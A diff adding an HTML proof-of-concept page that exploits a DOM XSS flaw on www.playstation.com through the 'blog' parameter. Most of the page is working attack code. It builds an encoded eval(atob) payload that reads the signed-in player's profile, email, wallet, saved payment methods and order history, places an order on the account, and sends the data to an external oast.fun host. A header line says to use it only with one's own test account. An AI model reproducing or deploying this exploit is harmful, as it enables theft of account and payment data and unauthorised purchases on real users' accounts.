@@ -1,0 +1,48 @@
+<!doctype html><meta charset=utf-8><meta name="robots" content="noindex, nofollow"><title>Ghost of Yotei patch notes</title>
+<style>body{font:18px/1.5 sans-serif;padding:24px}a{font-size:20px}</style>
+<h1>Security test: attacker's page</h1>
+<p>Use only with your own test account. This page demonstrates DOM XSS on www.playstation.com through the blog parameter.</p>
+<p><a id=x>Ghost of Yotei patch notes (reads the account, orders one free game)</a></p>
+<p><a id=y>Alert only (reads and orders nothing)</a></p>
+<p><a id=z>Control: same code after #, normal blog value</a></p>
+<script id=payload type="text/plain">(async()=>{
+const S=JSON.stringify,U=encodeURIComponent,E='https://web.np.playstation.com/api/graphql/v1/op',
+X=h=>({persistedQuery:{version:1,sha256Hash:h}}),
+H={'content-type':'application/json','apollographql-client-name':'@sie-private/web-commerce-anywhere'},
+O={credentials:'include',referrerPolicy:'origin',headers:H},
+g=(o,h,v)=>fetch(E+'?operationName='+o+'&variables='+U(S(v))+'&extensions='+U(S(X(h))),O).then(r=>r.json()).then(r=>r.data),
+hist=async()=>(await g('transactionHistoryRetrieve','5b40f778091eb1c8e47adbfffb6a72bcee9b5fd1deb33e3ea5373989ca89773c',{endDate:new Date(Date.now()+6e4).toISOString(),startDate:'2026-12-01T00:00:00.000Z',limit:15})).transactionHistoryRetrieve.transactions.map(t=>t.id+' '+t.date+' '+((t.purchaseDetails||{}).productPurchases||[]).map(p=>p.productName+' '+p.totalFormatted).join(', '));
+// 1. who the player is
+const p=(await g('getProfileOracle','fc0d765f537f3dce3e0d91c71e85daa401042ba43066acde9f8f584faced10df',{})).oracleUserProfileRetrieve;
+// 2. orders, wallet, saved payment methods
+const before=await hist();
+const w=(await g('WalletRetrieve','8d082fe4a2f7a98d1fe9c7ebca40d8091ffde986832bf18e21d9c88da52c25e2',{})).webPaymentsWalletRetrieve;
+const m=(await g('PaymentInstrumentsWithDefaultRetrieve','8e32ea231c68ce12e4bf41108d2c40a456627f2681ee53d39869a880fe6afdfd',{tenant:'PSN'})).webPaymentsInstrumentsWithDefaultRetrieve;
+// 3. order a free game on the player's account
+const b=await(await fetch(E,{...O,method:'POST',body:S({operationName:'backgroundPurchase',variables:{skuItems:[{skuId:'SKU'}]},extensions:X('65e92499a12c0c3c717f7c1a47d0112dc6c63056f9ef9da8adcfd463dc195a57')})})).json();
+const id=b.data&&b.data.webCheckoutCartBuyNow?b.data.webCheckoutCartBuyNow.id:null;
+await new Promise(r=>setTimeout(r,4000));
+// 4. order details hold the email address
+const c=(await g('OrderDetailsFromArkham','cfdb51e8c13113c5ba3e1de2282265a3ad930e8e127eb4b5b2fccdbee646d641',{orderId:id||before[0].split(' ')[0]})).orderDetails.customerInformation;
+const d={runningOn:document.domain,name:p.name,email:c.email,onlineId:p.onlineId,accountId:p.accountId,age:p.age,locale:p.locale,wallet:w.currentAmountForDisplay,savedPaymentMethods:m.instruments,ordersBefore:before,newOrder:id||S(b),ordersAfter:await hist()};
+// 5. send it to the attacker
+fetch('https://1iokrairs9ktkko8h90iipiaqy5m9x711.oast.fun/?d='+U(S(d)),{mode:'no-cors',referrerPolicy:'origin'});
+const e=document.createElement('pre');e.style.cssText='font:15px/1.4 monospace;padding:20px;white-space:pre-wrap;color:#000;background:#fff';
+e.textContent='Attacker script running on '+document.domain+'\nRead from the signed-in player and sent to the attacker:\n\n'+S(d,null,2);document.body.replaceChildren(e);
+setTimeout(()=>alert(document.domain),1500)
+})().catch(e=>{document.body.textContent='error '+e})</script>
+<script>
+const ID='41evwXP4v2oQL5B',ART='g1aBN2w4RqJXrRW',BASE='https://www.playstation.com/en-gb/games/ghost-of-yotei/?article='+ART+'&blog=';
+const sku=new URLSearchParams(location.search).get('sku')||'UP1477-PPSA04476_00-FALLGUYS00000000-U001';
+// second pass: after the click the URL parser deletes the tab, onerr<TAB>or becomes onerror
+const P='%22%3E%3Cimg src%3Dq7 onerr\tor%3DouterHTML=decodeURI(performance.getEntries()[0].name)%3E';
+// jetstream-search is PlayStation's own class: fixed, 100vw x 100vh, z-index 10000
+const T='q7"><a class="ls-blogs-article__nav-links jetstream-search" href="&quest;article='+ART+'&amp;p=@PAD@x&amp;blog='+P;
+// 1350 spaces grow to %20 in the second address; above 4096 characters the browser sends only the origin as Referer
+const blog=encodeURIComponent(T+'/../'+ID).replace('%40PAD%40','+'.repeat(1350));
+const frag=js=>'#'+encodeURIComponent('"><img src=x onerror='+js+'>').replace(/%(3D|2F|2B)/g,decodeURIComponent);
+const code=payload.textContent.replace('SKU',sku).replace(/^\/\/.*\n/gm,'');
+x.href=BASE+blog+frag("eval(atob('"+btoa(code)+"'))");
+y.href=BASE+blog+frag('alert(document.domain)');
+z.href=BASE+ID+frag('alert(document.domain)');
+</script>
